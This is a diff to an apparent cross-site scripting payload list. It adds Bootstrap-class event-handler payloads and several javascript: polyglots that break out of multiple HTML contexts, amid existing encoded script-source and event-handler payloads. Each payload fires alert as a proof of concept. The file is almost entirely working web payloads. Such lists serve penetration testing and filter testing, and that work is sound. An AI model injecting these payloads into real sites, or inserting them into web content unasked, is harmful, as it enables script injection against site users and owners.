@@ -1041,6 +1041,8 @@ x<template shadowrootmode=open><slot onslotchange=alert(1)>
 <audio src=data:,%23EXTM3U%0A%23EXT-X-TARGETDURATION:1%0A%23EXT-X-KEY:METHOD=AES-128,URI=%22skd:%22%0A%23EXTINF:1%0Ax onwebkitneedkey=alert(1)></audio>
 <video src=data:,%23EXTM3U%0A%23EXT-X-TARGETDURATION:1%0A%23EXT-X-KEY:METHOD=AES-128,URI=%22skd:%22%0A%23EXTINF:1%0Ax onwebkitneedkey=alert(1)></video>
 <usermedia onstream=alert(1)>
+<xss class=progress-bar-animated onanimationstart=alert(1)>
+<xss class=\"carousel slide\" data-ride=carousel data-interval=100 ontransitionend=alert(1)><xss class=carousel-inner><xss class=\"carousel-item active\"></xss><xss class=carousel-item></xss></xss></xss>
 <script src=data:text/javascript;base64,YWxlcnQoMSk=><\/script>
 <script src=data:text/javascript;base64,&#x59;&#x57;&#x78;&#x6c;&#x63;&#x6e;&#x51;&#x6f;&#x4d;&#x53;&#x6b;&#x3d;><\/script>
 <script src=data:text/javascript;base64,%59%57%78%6c%63%6e%51%6f%4d%53%6b%3d><\/script>
@@ -1048,6 +1050,9 @@ x<template shadowrootmode=open><slot onslotchange=alert(1)>
 <iframe src=\"javascript:'&#x25;&#x33;&#x43;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x25;&#x33;&#x45;&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;&#x25;&#x33;&#x43;&#x25;&#x32;&#x46;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x25;&#x33;&#x45;'\"><\/iframe>
 <svg><script>&#x5c;&#x75;&#x30;&#x30;&#x36;&#x31;&#x5c;&#x75;&#x30;&#x30;&#x36;&#x63;&#x5c;&#x75;&#x30;&#x30;&#x36;&#x35;&#x5c;&#x75;&#x30;&#x30;&#x37;&#x32;&#x5c;&#x75;&#x30;&#x30;&#x37;&#x34;(1)<\/script><\/svg>
 <img src=x onerror=location=atob`amF2YXNjcmlwdDphbGVydChkb2N1bWVudC5kb21haW4p`>
+javascript:\/*--><\/title><\/style><\/textarea><\/script><\/xmp><svg\/onload='+\/\"\/+\/onmouseover=1\/+\/[*\/[]\/+alert(1)\/\/'>
+javascript:\"\/*'\/*`\/*--><\/noscript><\/title><\/textarea><\/style><\/template><\/noembed><\/script><html \\\"\n onmouseover=\/*&lt;svg\/*\/onload=alert()\/\/>
+javascript:/*--><\/title><\/style><\/textarea><\/script><\/xmp><details\/open\/ontoggle='+\/`\/+\/\"\/+\/onmouseover=1\/+\/[*\/[]\/+alert(\/@PortSwiggerRes\/)\/\/'>
 <iframe src=\"javascript:alert(1)\">
 <a href=\"javascript:alert(1)\">XSS</a>
 <a href=\"JaVaScript:alert(1)\">XSS</a>
